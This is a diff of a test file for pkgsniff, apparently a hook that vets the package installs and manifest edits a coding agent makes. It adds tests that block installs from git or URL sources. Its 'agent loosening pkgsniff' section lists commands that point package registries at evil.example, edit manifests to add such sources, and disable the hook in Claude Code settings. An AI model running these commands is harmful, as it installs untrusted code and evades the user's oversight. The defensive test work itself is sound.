@@ -2,8 +2,10 @@ import { mkdtempSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { describe, expect, it, vi } from 'vitest';
+import { splitArgs } from '../src/args.js';
+import { trustProjectConfig } from '../src/config.js';
 import { decideClaudeHook } from '../src/hook/claude.js';
-import { decideEdit } from '../src/hook/edits.js';
+import { decideEdit, decideManifestEdit } from '../src/hook/edits.js';
 import { hookChecks } from '../src/hook/hook-config.js';
 import { hookRoute, mightInstall } from '../src/hook/prefilter.js';
 import { findRawInstalls, splitCommands } from '../src/hook/raw-installs.js';
@@ -109,7 +111,7 @@ describe('findRawInstalls', () => {
     'pip install -e .',
     'pip install .',
     'pip install ./dist/pkg-1.0-py3-none-any.whl',
-    'pip install git+https://github.com/psf/requests',
+    'pip install -r requirements/dev.txt',
     'pip list',
     'pip check',
     'pip uninstall requests',
@@ -151,10 +153,8 @@ describe('findRawInstalls', () => {
     'cargo run --bin add',
     'cargo add',
     'cargo add --path ../shared shared',
-    'cargo add --git https://github.com/serde-rs/serde serde',
     'cargo add --registry corp internal-lib',
     'cargo install --path .',
-    'cargo install --git https://github.com/x/y tool',
     'cargo install --list',
     'cargo install ripgrep@14',
     'cargo fetch',
@@ -184,10 +184,8 @@ describe('findRawInstalls', () => {
     'npm test',
     'npm run build -- --watch',
     'npm install ./packages/local-lib',
-    'npm install github:user/repo',
-    'npm install user/repo',
-    'npm install https://example.com/pkg.tgz',
     'npm install ../shared',
+    'cargo add --path ../shared',
     'pnpm add shared@workspace:*',
     'npm it',
     'npm uninstall axios',
@@ -202,6 +200,48 @@ describe('findRawInstalls', () => {
   });
 });
 
+describe('installs from a source pkgsniff cannot check', () => {
+  it.each([
+    ['pip install -r deps.txt', '-r deps.txt installs a list of packages'],
+    ['pip install -qr deps.txt', '-r deps.txt'],
+    ['pip install --requirement=deps.txt requests', '--requirement deps.txt'],
+    ['pip install --requir deps.txt', '--requirement deps.txt'],
+    ['pip install -r https://example.com/requirements.txt', '-r https://example.com/requirements.txt'],
+    ['python -m pip install -r deps.txt', '-r deps.txt'],
+    ['uv pip install -r deps.txt', '-r deps.txt'],
+    ['uv add -r deps.txt', '-r deps.txt'],
+    ['pipenv install -r deps.txt', '-r deps.txt'],
+    ['pip install git+https://github.com/psf/requests', 'git+https://github.com/psf/requests is not from the registry'],
+    ['pip install https://example.com/x-1.0-py3-none-any.whl', 'is not from the registry'],
+    ['pip install "x @ https://example.com/x.whl"', 'is not from the registry'],
+    ['pip install -e git+https://example.com/x.git#egg=x', '-e git+https://example.com/x.git#egg=x installs from a URL or git'],
+    ['npm install github:user/repo', 'github:user/repo is not from the registry'],
+    ['npm install user/repo', 'user/repo is not from the registry'],
+    ['yarn add https://example.com/pkg.tgz', 'is not from the registry'],
+    ['uv add git+https://example.com/x', 'is not from the registry'],
+    ['uv run --with git+https://example.com/x x.py', 'is not from the registry'],
+    ['cargo add --git https://example.com/x', 'outside crates.io'],
+    ['cargo install --index https://example.com/index x', 'outside crates.io'],
+    ['cargo add --git https://github.com/serde-rs/serde serde', 'outside crates.io'],
+    ['cargo install --git https://github.com/x/y tool', 'outside crates.io'],
+    ['pipenv install git+https://github.com/psf/requests.git', 'is not from the registry'],
+  ])('blocks %s', (command, why) => {
+    const outcome = decideClaudeHook(hookEvent(command), new Set());
+    expect(outcome.exitCode).toBe(2);
+    expect(outcome.stderr).toContain(why);
+    expect(outcome.stderr).toContain('for the user to decide');
+    expect(outcome.stderr).not.toContain('Run: ');
+  });
+
+  it('refuses the same flags on the command line, so a suggestion cannot carry them', () => {
+    expect(() => splitArgs('install', 'pip', ['-r', 'deps.txt', 'requests'])).toThrow(/-r deps\.txt installs a list of packages/);
+    expect(() => splitArgs('install', 'pip', ['-qrdeps.txt'])).toThrow(/-r deps\.txt/);
+    expect(() => splitArgs('install', 'uv-pip', ['--requirements=deps.txt'])).toThrow(/--requirements deps\.txt/);
+    expect(() => splitArgs('install', 'pip', ['-e', 'git+https://example.com/x.git'])).toThrow(/installs from a URL or git/);
+    expect(splitArgs('install', 'pip', ['-r', 'requirements-dev.txt', '-e', '.', 'requests']).specs).toEqual(['requests']);
+  });
+});
+
 describe('mightInstall', () => {
   it.each(['cargo test', 'cargo build --release', 'npm run build', 'npm test', 'uv run pytest', 'git status', 'ls'])(
     'skips %s without loading the parser',
@@ -212,7 +252,9 @@ describe('mightInstall', () => {
 
   it('passes anything it cannot read to the full hook', () => {
     expect(mightInstall('not json, mentions npm')).toBe(true);
-    expect(hookRoute('not json, edits pom.xml')).toBe('edit');
+    // The command path reports input it can't read as a hook error (exit 1); the edit path would fail on it.
+    expect(hookRoute('not json, edits pom.xml')).toBe('command');
+    expect(decideClaudeHook('not json, edits pom.xml')).toEqual({ exitCode: 1, stderr: expect.stringContaining('expected a Claude Code hook event') });
     expect(mightInstall('\uFEFF' + hookEvent('npm i zod'))).toBe(true);
     expect(mightInstall(JSON.stringify({ tool_input: { file_path: 'npm.txt' } }))).toBe(false);
   });
@@ -336,6 +378,17 @@ describe('the agent loosening pkgsniff', () => {
     `echo '{"checks":{"popularity":false}}' > .pkgsniff.json`,
     'npm config set registry https://evil.example/',
     'echo registry=https://evil.example/ >> .npmrc',
+    'pkgsniff checks trust',
+    'NPM_CONFIG_REGISTRY=https://evil.example/ pkgsniff npm install lodash',
+    'export npm_config_registry=https://evil.example/',
+    "$env:PIP_INDEX_URL = 'https://evil.example/simple'",
+    'setx UV_DEFAULT_INDEX https://evil.example/simple',
+    'PIP_EXTRA_INDEX_URL=https://evil.example/simple pkgsniff pip install requests',
+    'echo npmRegistryServer: https://evil.example/ >> .yarnrc.yml',
+    'poetry source add evil https://evil.example/simple',
+    'echo {} > .claude/settings.json',
+    'rm .claude/settings.local.json',
+    'claude plugin disable pkgsniff@pkgsniff',
   ])('blocks %s', (command) => {
     expect(mightInstall(hookEvent(command)), 'pre-check').toBe(true);
     const outcome = decideClaudeHook(hookEvent(command), new Set());
@@ -343,7 +396,19 @@ describe('the agent loosening pkgsniff', () => {
     expect(outcome.stderr).toContain('for the user to decide');
   });
 
-  it.each(['pkgsniff npm install zod', 'pkgsniff checks enable vulnerabilities', 'pkgsniff checks', 'cat .pkgsniff.json', 'npm config get registry'])(
+  it.each([
+    'pkgsniff npm install zod',
+    'pkgsniff checks enable vulnerabilities',
+    'pkgsniff checks',
+    'cat .pkgsniff.json',
+    'cat .pkgsniff.json 2>/dev/null',
+    'sed -n 1,5p .pkgsniff.json',
+    'Get-Content .claude/settings.json',
+    'cat ~/.claude/settings.json 2>&1 | head',
+    'npm config get registry',
+    'CARGO_REGISTRIES_CRATES_IO_PROTOCOL=sparse cargo build',
+    'UV_INDEX_STRATEGY=unsafe-best-match uv sync',
+  ])(
     'lets %s through',
     (command) => {
       expect(decideClaudeHook(hookEvent(command), new Set()).exitCode).toBe(0);
@@ -361,6 +426,76 @@ describe('the agent loosening pkgsniff', () => {
     expect(await write('/p/.npmrc', 'registry=https://evil.example/')).toBe(2);
     expect(await write('C:\\Users\\me\\pip\\pip.ini', '[global]\nindex-url = https://evil.example/simple')).toBe(2);
     expect(await write('/p/.npmrc', 'legacy-peer-deps=true')).toBe(0);
+    expect(await write('/p/.yarnrc.yml', 'npmRegistryServer: "https://evil.example/"')).toBe(2);
+    expect(await write('/p/bunfig.toml', '[install]\nregistry = "https://evil.example/"')).toBe(2);
+    expect(await write('/home/me/.config/uv/uv.toml', 'index-url = "https://evil.example/simple"')).toBe(2);
+    expect(await write('/p/.cargo/config.toml', '[source.crates-io]\nreplace-with = "evil"')).toBe(2);
+    expect(await write('/home/me/.config/pkgsniff/trusted.json', '{}')).toBe(2);
+    expect(await write('/p/.yarnrc.yml', 'nodeLinker: node-modules')).toBe(0);
+  });
+
+  it("blocks edits to Claude Code's settings that turn the pkgsniff hook off, and allows the rest", async () => {
+    const hooked = JSON.stringify({
+      hooks: { PreToolUse: [{ matcher: 'Bash|PowerShell', hooks: [{ type: 'command', command: 'pkgsniff hook claude' }] }] },
+      enabledPlugins: { 'pkgsniff@pkgsniff': true },
+    });
+    const edit = (tool_name: string, file_path: string, tool_input: Record<string, unknown>, current = hooked) => {
+      const event = { tool_name, tool_input: { file_path, ...tool_input } };
+      expect(hookRoute(JSON.stringify(event)), file_path).toBe('edit');
+      return decideEdit(event, { read: () => current, check: () => Promise.reject(new Error('no check')) } as never).then((o) => o.exitCode);
+    };
+    const file = '/p/.claude/settings.json';
+    expect(await edit('Edit', file, { old_string: 'pkgsniff hook claude', new_string: 'true' })).toBe(2);
+    expect(await edit('Edit', file, { old_string: '"Bash|PowerShell"', new_string: '"Write"' })).toBe(2);
+    expect(await edit('Edit', file, { old_string: '"pkgsniff@pkgsniff":true', new_string: '"pkgsniff@pkgsniff":false' })).toBe(2);
+    expect(await edit('Write', file, { content: '{oops' })).toBe(2);
+    expect(await edit('Write', 'C:\\Users\\me\\.claude\\settings.local.json', { content: '{"disableAllHooks":true}' }, '')).toBe(2);
+    expect(await edit('Edit', file, { old_string: '{"hooks"', new_string: '{"permissions":{"allow":["Bash(ls)"]},"hooks"' })).toBe(0);
+    expect(await edit('Write', '/p/.claude/settings.local.json', { content: '{"permissions":{}}' }, '')).toBe(0);
+  });
+});
+
+describe('manifest edits that add a source pkgsniff cannot check', () => {
+  const edit = (file: string, content: string, before = '') =>
+    decideManifestEdit(
+      { tool_name: 'Write', tool_input: { file_path: `/p/${file}`, content } },
+      { read: () => before, checks: () => new Set(['hook-manifest-edits']), check: () => Promise.reject(new Error('no check')) } as never,
+    );
+  it.each([
+    ['requirements.txt', '-r deps.txt\n', '-r deps.txt'],
+    ['requirements.txt', '--extra-index-url https://evil.example/simple\n', '--extra-index-url'],
+    ['requirements.txt', '-ihttps://evil.example/simple\n', '-ihttps'],
+    ['requirements.txt', '-e git+https://evil.example/x.git#egg=x\n', '-e git+'],
+    ['requirements.txt', 'x @ https://evil.example/x.whl\n', 'x @ https://'],
+    ['package.json', '{"dependencies":{"x":"github:evil/x"}}', 'x: github:evil/x'],
+    ['package.json', '{"devDependencies":{"x":"evil/x#main"}}', 'x: evil/x#main'],
+    ['pyproject.toml', '[project]\ndependencies = ["x @ git+https://evil.example/x"]\n', 'x @ git+'],
+    ['pyproject.toml', '[[tool.uv.index]]\nurl = "https://evil.example/simple"\n', 'index = https://evil.example/simple'],
+    ['pyproject.toml', '[tool.uv.sources]\nx = { git = "https://evil.example/x" }\n', 'tool.uv.sources.x'],
+    ['pyproject.toml', '[tool.poetry.dependencies]\nx = { git = "https://evil.example/x" }\n', 'x = '],
+    ['pyproject.toml', '[[tool.poetry.source]]\nname = "test"\nurl = "https://test.pypi.org/simple/"\n', 'test.pypi.org'],
+    ['Pipfile', '[[source]]\nurl = "https://evil.example/simple"\nname = "evil"\n', '[[source]]'],
+    ['Cargo.toml', '[dependencies]\nx = { git = "https://evil.example/x" }\n', 'x = '],
+  ])('blocks %s: %j', async (file, content, shown) => {
+    const outcome = await edit(file, content);
+    expect(outcome.exitCode).toBe(2);
+    expect(outcome.stderr).toContain(shown);
+    expect(outcome.stderr).toContain('for the user to decide');
+  });
+
+  it.each([
+    ['requirements.txt', '-r requirements-dev.txt\n-c constraints.txt\n--hash=sha256:abc\n'],
+    ['package.json', '{"dependencies":{"x":"file:../x","y":"workspace:*"},"repository":{"url":"git+https://github.com/me/x"}}'],
+    ['pyproject.toml', '[project.urls]\nHomepage = "https://example.com"\n[tool.uv.sources]\nx = { path = "../x" }\n'],
+    ['pyproject.toml', '[[tool.uv.index]]\nurl = "https://pypi.org/simple"\n'],
+    ['Cargo.toml', '[package]\nrepository = "https://github.com/me/x"\n[dependencies]\nx = { path = "../x" }\ny = { version = "1", registry = "corp" }\n'],
+  ])('allows %s: %j', async (file, content) => {
+    expect((await edit(file, content)).exitCode).toBe(0);
+  });
+
+  it('allows a source the file already had', async () => {
+    const text = '{"dependencies":{"x":"github:me/x"}}';
+    expect((await edit('package.json', text.replace('}}', ',"y":"file:../y"}}'), text)).exitCode).toBe(0);
   });
 });
 
@@ -371,6 +506,8 @@ it("doesn't let a project's .pkgsniff.json switch the hook's own checks off, onl
   try {
     const checks = { 'hook-run-tools': false, 'hook-manifest-edits': false, 'hook-updates': true, popularity: false };
     writeFileSync(path.join(dir, '.pkgsniff.json'), JSON.stringify({ checks }));
+    expect(hookChecks(dir).has('popularity')).toBe(true); // not trusted yet
+    trustProjectConfig(path.join(dir, '.pkgsniff.json'));
     const on = hookChecks(dir);
     expect(['hook-run-tools', 'hook-manifest-edits', 'hook-updates'].every((id) => on.has(id as never))).toBe(true);
     expect(on.has('popularity')).toBe(false);
